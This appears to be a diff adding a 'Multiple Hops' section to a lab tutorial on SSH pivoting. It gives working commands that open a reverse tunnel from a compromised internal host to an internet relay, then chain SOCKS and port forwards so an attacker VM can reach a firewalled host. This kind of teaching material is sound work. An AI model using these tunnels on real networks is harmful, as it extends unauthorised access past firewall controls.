@@ -119,3 +119,51 @@ steak.test.ssh
 ```
 
 Now we have access to our shell on `steak` using `chicken` as an intermediary hop.
+
+# SSH Tunnel: Multiple Hops
+
+Hosts involved:
+
+* chicken (192.168.1.244)
+* porkchop (192.168.1.243)
+* steak (192.168.1.184)
+* attackVM (192.168.1.134)
+
+In this scenario, we've got a shell on both `porkchop` and `steak`, but they both live behind a firewall preventing inbound SSH connections.  Assert that `steak` can only talk to `porkchop` and other internal hosts, but cannot access the internet, while `chicken` is out on the internet.  Our `attackVM` is behind some kind of NAT or firewall and cannot receive inbound connections.
+
+![Awful Network Diagram](https://i.imgur.com/Ngwbdqh.png)
+
+Our goal is to use our shell on `steak` to browse the rest of the internal infrastructure.
+
+1. From `porkchop`, reverse SSH tunnel to `chicken` with a listener on **1111**.
+
+```
+sandwich@porkchop:~$ ssh -o StrictHostKeyChecking=no -o TCPKeepAlive=yes -p 22 -N -f -R 1111:localhost:4444 tuna@chicken.test.ssh
+```
+
+2. From `porkchop`, ssh to `steak` and set up a dynamic (`-D`) SOCKS listener on **8585**.  Note that SSH is listening on port **5555** on `steak`.
+
+```
+sandwich@porkchop:~$ ssh -f -n -N -D 8585 -p 5555 filet@steak.test.ssh
+```
+
+3. From `chicken`, create a local (`-L`) port forward to the dynamic SOCKS listener on `porkchop`.  Note that SSH is listening on port **4444** on `porkchop`.
+
+```
+tuna@chicken:~$ ssh -f -n -N -L 127.0.0.1:8585:127.0.0.1:8585 -p 1111 sandwich@localhost
+```
+
+4. From `attackVM`, create a local (`-L`) port forward to complete the connection.
+
+```
+attackVM $ ssh -f -n -N -L 127.0.0.1:8585:127.0.0.1:8585 tuna@chicken.test.ssh
+attackVM $ curl --socks5 127.0.0.1:8585 http://steak.test.ssh/steak.php
+<html>
+<body>
+<p>Did you say steak?</p>
+<p>192.168.1.184</p>
+</body>
+</html>
+```
+
+We now have a tunnel to `steak` from `attackVM` connecting through `chicken` then through `porkchop`.
